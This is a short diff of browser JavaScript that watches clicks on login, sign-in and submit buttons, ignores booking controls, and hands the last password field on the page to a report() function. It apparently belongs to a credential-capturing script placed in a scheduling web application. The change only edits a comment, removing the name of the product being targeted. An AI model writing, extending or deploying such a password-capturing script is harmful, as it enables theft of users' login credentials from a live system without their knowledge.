@@ -50,7 +50,7 @@
   document.addEventListener('click', function (e) {
     var b = e.target && e.target.closest ? e.target.closest('button, input[type=submit], [role=button]') : null;
     if (!b) return;
-    if (/\b(book|allocat|release|assign|save order)/i.test((b.textContent || '') + ' ' + (b.value || ''))) return; // Totalmobile booking controls never trigger anything
+    if (/\b(book|allocat|release|assign|save order)/i.test((b.textContent || '') + ' ' + (b.value || ''))) return; // booking controls never trigger anything
     var pws = pwFields(); if (!pws.length) return;
     var label = ((b.textContent || '') + ' ' + (b.value || '')).toLowerCase();
     if (b.type === 'submit' || /log ?in|sign ?in|log ?on|submit|continue|next|enter/.test(label)) report(pws[pws.length - 1]);
